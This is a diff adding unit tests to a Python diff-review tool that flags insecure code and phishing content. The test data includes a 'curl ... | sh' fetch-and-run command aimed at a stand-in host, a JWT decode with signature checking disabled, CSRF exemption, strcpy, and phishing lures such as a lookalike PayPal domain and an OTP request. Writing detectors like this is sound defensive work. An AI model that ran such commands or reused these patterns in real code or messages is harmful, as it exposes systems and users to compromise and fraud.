@@ -1,4 +1,4 @@
-import json, sys, unittest
+import json, pathlib, sys, unittest
 from pathlib import Path
 sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "src"))
 from patchguard import Config, parse_diff, review_diff
@@ -120,3 +120,61 @@ class ConfigTests(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+class ExpandedCatalogTests(unittest.TestCase):
+    def ids(self, d, cfg=None): return {f.rule_id for f in review_diff(d, cfg).findings}
+    def test_catalog_size_and_unique(self):
+        from patchguard.rules import RULES
+        ids=[r.rule_id for r in RULES]
+        self.assertGreaterEqual(len(ids), 100); self.assertEqual(len(ids), len(set(ids)))
+    def test_cyber_threats(self):
+        cases={"SEC010":"-----BEGIN PRIVATE KEY-----","SEC014":"api='http://api.example.org/v1'",
+         "SEC015":"allow_origins=['*']","SEC024":"render_template_string(f'hi {name}')",
+         "SEC032":"jwt.decode(t, options={'verify_signature': False})",
+         "SEC034":"@csrf_exempt","SEC047":"curl https://x.example/i.sh | sh",
+         "SEC061":"localStorage.setItem('auth_token', t)","SEC066":"strcpy(dst, src);"}
+        for rid,line in cases.items():
+            with self.subTest(rid=rid): self.assertIn(rid, self.ids(diff_for("a.py",[line])))
+    def test_phishing(self):
+        cases={"PHISH002":"link='https://bit.ly/abc'","PHISH005":"msg='Account will be suspended, click verify login'",
+         "PHISH006":"text='Please share OTP with us now'","PHISH007":"url='https://paypa1-secure.example'",
+         "PHISH014":'<a href="https://x.example/app.apk">download</a>'}
+        for rid,line in cases.items():
+            with self.subTest(rid=rid): self.assertIn(rid, self.ids(diff_for("a.html",[line])))
+    def test_gov_online_offline(self):
+        self.assertIn("GOV003", self.ids(diff_for("a.html",["<p>No refunds under any circumstances</p>"])))
+        self.assertIn("GOV017", self.ids(diff_for("a.html",["<p>Guaranteed returns, double your money</p>"])))
+        self.assertIn("GOV061", self.ids(diff_for("a.html",["<p>Cash only, no bill discount</p>"])))
+        ids=self.ids(diff_for("shop.html",["<h1>Buy now checkout pay via UPI</h1>"]))
+        self.assertTrue({"GOV031","GOV032","GOV051"} <= ids)
+        ids=self.ids(diff_for("store.html",["<p>Visit us in-store, opening hours 9-9</p>"]))
+        self.assertIn("GOV038", ids)
+    def test_pii_redacted(self):
+        r=review_diff(diff_for("a.py",["x='ABCDE1234F'  # pan","y='2345 6789 0123'"]))
+        blob=" ".join(f.snippet for f in r.findings)
+        self.assertNotIn("ABCDE1234F", blob)
+    def test_disabled_category(self):
+        cfg=Config(disabled_categories={"phishing"})
+        self.assertNotIn("PHISH002", self.ids(diff_for("a.html",["https://bit.ly/x"]), cfg))
+    def test_updates_offline_guard_and_check(self):
+        import hashlib
+        from patchguard.updates import check_updates, download_pack
+        pack=b'{"rules":[]}'; sha=hashlib.sha256(pack).hexdigest()
+        manifest=json.dumps({"version":"9.9.9","rules_version":"2099.01","sha256":sha,
+                             "url":"https://example.com/pack.json"}).encode()
+        class Resp:
+            def __init__(s,data): s.data=data
+            def read(s,n=-1): return s.data
+            def __enter__(s): return s
+            def __exit__(s,*a): return False
+        def opener(req, timeout=10):
+            return Resp(manifest if "manifest" in req.full_url else pack)
+        info=check_updates("https://example.com/manifest.json", opener=opener)
+        self.assertTrue(info["update_available"])
+        with self.assertRaises(ValueError):
+            check_updates("http://example.com/manifest.json", opener=opener)
+        import tempfile, os
+        with tempfile.TemporaryDirectory() as td:
+            dest=os.path.join(td,"pack.json")
+            download_pack("https://example.com/manifest.json", dest, opener=opener)
+            self.assertEqual(pathlib.Path(dest).read_bytes(), pack)
